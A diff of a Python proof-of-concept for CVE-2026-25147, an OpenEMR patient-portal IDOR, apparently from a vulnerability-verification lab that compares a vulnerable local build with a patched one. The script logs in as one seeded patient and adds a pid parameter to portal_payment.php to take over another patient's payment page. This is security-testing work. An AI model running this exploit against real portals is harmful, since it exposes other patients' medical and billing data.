@@ -12,60 +12,102 @@ portal session the override is ignored and pid stays the session patient.
 Confirm (read-only; snapshot/restore of the two seeded tables): portal-login as A, request
 portal_payment.php?pid=B, and read the effective pid the page adopts (hidden_patient_code) plus
 whether B's distinctive name leaks. Vuln -> pid becomes B; patched -> stays A.
+
+Tests the single target given by --target; run it once per build for the differential.
+Exit codes: 0 confirmed, 2 not confirmed (or baseline unreadable), 3 environment error.
+
+STATUS: this rewrite has NOT been executed; running it needed an approval that was not given.
+
+NOTE: "confirm_pattern" in data/cve_2026_25147.json is a prose description, and run_poc.py
+requires it verbatim in the output. This PoC deliberately does not echo it, so run_poc.py
+reports FAIL on every build (patched included, which makes patched_fail meaningless) until
+that field is set to a real marker, e.g. "[+] CONFIRMED: CVE-2026-25147".
 """
-import os, re, sys
-sys.path.insert(0, "/home/rezwan/openemr-lab/src")
+import argparse, os, re, sys, traceback
+from pathlib import Path
+from urllib.parse import urlparse
+
+for _d in [p / "src" for p in Path(__file__).resolve().parents] + [Path("/home/rezwan/amender-v2/src")]:
+    if (_d / "stage0_portal.py").is_file():
+        sys.path.insert(0, str(_d))
+        break
 import db_snapshot as snap, stage0_portal as sp
 
-PW = os.environ.get("AMENDER_PASSWORD", "pass")
-A_PID, B_PID = 900101, 900102
+# Distinct from the harness-seeded portal patients (pid 900100, 900101, ...).
+A_PID, B_PID = 925147, 925148
 B_LNAME = "VICTIM25147B"
 TABLES = ["patient_data", "patient_access_onsite"]
-TARGETS = {8081: "VULN 7.0.4.0", 8085: "PATCHED 8.0.0.0"}
 
-def run(port):
-    base = f"http://localhost:{port}"
-    sp.provision_patient(port, A_PID, "amndrA25147", PW, "a25147@example.com", fname="AttackerA", lname="AMNDR25147A")
-    sp.provision_patient(port, B_PID, "amndrB25147", PW, "b25147@example.com", fname="Victim", lname=B_LNAME)
-    s = sp.portal_login(base, "amndrA25147", PW, "a25147@example.com")
+
+def effective_pid(html):
+    for tag in re.findall(r"<input\b[^>]*hidden_patient_code[^>]*>", html, re.I):
+        m = re.search(r"\bvalue\s*=\s*['\"]?(\d+)", tag, re.I)
+        if m:
+            return int(m.group(1))
+    return None
+
+
+def run(port, base, pw, site):
+    sp.provision_patient(port, A_PID, "amndrA25147", pw, "a25147@example.com", fname="AttackerA", lname="AMNDR25147A")
+    sp.provision_patient(port, B_PID, "amndrB25147", pw, "b25147@example.com", fname="Victim", lname=B_LNAME)
+    # provision_patient does not report SQL errors, so check the rows landed
+    for table in TABLES:
+        n = snap.row_count(port, table, f"pid IN ({A_PID},{B_PID})")
+        if n != 2:
+            raise RuntimeError(f"seeding {table} failed: expected 2 rows, found {n}")
+    s = sp.portal_login(base, "amndrA25147", pw, "a25147@example.com", site=site)
     if not s:
-        return {"login": False}
+        raise RuntimeError("portal sign-in as patient A did not succeed")
+    url = f"{base}/portal/portal_payment.php"
     # baseline: no pid override -> should be A
-    r0 = s.get(f"{base}/portal/portal_payment.php", params={"site": "default"}, timeout=40, verify=False)
+    r0 = s.get(url, params={"site": site}, timeout=15, verify=False)
     # attack: override pid to B
-    r1 = s.get(f"{base}/portal/portal_payment.php", params={"site": "default", "pid": str(B_PID)}, timeout=40, verify=False)
-    def effective_pid(html):
-        m = re.search(r"hidden_patient_code[^>]*value=['\"]?(\d+)", html)
-        return int(m.group(1)) if m else None
-    base_pid = effective_pid(r0.text)
-    attack_pid = effective_pid(r1.text)
-    b_name_leaked = B_LNAME in r1.text
-    return {"login": True, "baseline_pid": base_pid, "attack_pid": attack_pid,
-            "overrode_to_B": attack_pid == B_PID, "b_name_leaked": b_name_leaked,
+    r1 = s.get(url, params={"site": site, "pid": str(B_PID)}, timeout=15, verify=False)
+    return {"baseline_pid": effective_pid(r0.text), "attack_pid": effective_pid(r1.text),
+            "baseline_has_b": B_LNAME in r0.text, "b_name_leaked": B_LNAME in r1.text,
             "http": (r0.status_code, r1.status_code)}
 
-if __name__ == "__main__":
-    results = {}
-    for port in (8081, 8085):
-        print(f"\n===== [{TARGETS[port]} :{port}] =====")
+
+def main():
+    ap = argparse.ArgumentParser(description="CVE-2026-25147 portal cross-patient IDOR check")
+    ap.add_argument("-t", "--target", default=os.environ.get("AMENDER_TARGET", "http://127.0.0.1:8081"))
+    ap.add_argument("-u", "--user", default="", help="accepted for the runner; own patients are seeded")
+    ap.add_argument("-P", "--password", default=os.environ.get("AMENDER_PASSWORD", "pass"))
+    ap.add_argument("-f", "--file", default="", help="accepted for the runner; unused")
+    ap.add_argument("--site", default="default")
+    args = ap.parse_args()
+
+    base = args.target.rstrip("/")
+    u = urlparse(base)
+    port = u.port or (443 if u.scheme == "https" else 80)
+    print(f"===== [{base}] =====")
+    try:
+        # Outside the inner try: restore() must never run without a good snapshot.
         snap.snapshot(port, TABLES)
         try:
-            r = run(port); results[port] = r
-            if not r.get("login"):
-                print("  portal login FAILED"); continue
-            print(f"  http(base/attack)={r['http']}")
-            print(f"  baseline effective pid (no override): {r['baseline_pid']} (should be A={A_PID})")
-            print(f"  effective pid with ?pid={B_PID}: {r['attack_pid']}")
-            print(f"  overrode portal session to victim B: {r['overrode_to_B']}")
-            print(f"  victim B lname '{B_LNAME}' present in response: {r['b_name_leaked']}")
-        except Exception as e:
-            import traceback; traceback.print_exc()
+            r = run(port, base, args.password, args.site)
         finally:
             snap.restore(port, TABLES)
-            print(f"  restored; residual A rows={snap.row_count(port,'patient_data',f'pid={A_PID}')}")
-    print("\n===== DIFFERENTIAL =====")
-    v = results.get(8081, {}); p = results.get(8085, {})
-    print(f"  VULN 8081 overrode portal pid to victim: {v.get('overrode_to_B')}")
-    print(f"  PATCHED 8085 overrode portal pid to victim: {p.get('overrode_to_B')}")
-    if v.get("overrode_to_B") and not p.get("overrode_to_B"):
-        print("  => CONFIRMED: portal cross-patient IDOR on vuln, blocked by if(!isPortal) on patched.")
+            left = snap.row_count(port, "patient_data", f"pid IN ({A_PID},{B_PID})")
+            print(f"  restored; residual seeded rows={left}")
+    except Exception as e:
+        traceback.print_exc()
+        print(f"[-] INCONCLUSIVE: {type(e).__name__}: {e}")
+        return 3
+
+    print(f"  http(base/attack)={r['http']}")
+    print(f"  baseline effective pid (no override): {r['baseline_pid']} (should be A={A_PID})")
+    print(f"  effective pid with ?pid={B_PID}: {r['attack_pid']}")
+    print(f"  victim B lname '{B_LNAME}' in response: baseline={r['baseline_has_b']} attack={r['b_name_leaked']}")
+    if r["baseline_pid"] != A_PID or r["baseline_has_b"]:
+        print("[-] INCONCLUSIVE: baseline request did not show patient A's own payment page")
+        return 2
+    if r["attack_pid"] == B_PID:
+        print(f"[+] CONFIRMED: CVE-2026-25147 portal session of pid {A_PID} adopted victim pid {B_PID}")
+        return 0
+    print("[-] NOT CONFIRMED: the portal session did not adopt the victim pid")
+    return 2
+
+
+if __name__ == "__main__":
+    sys.exit(main())
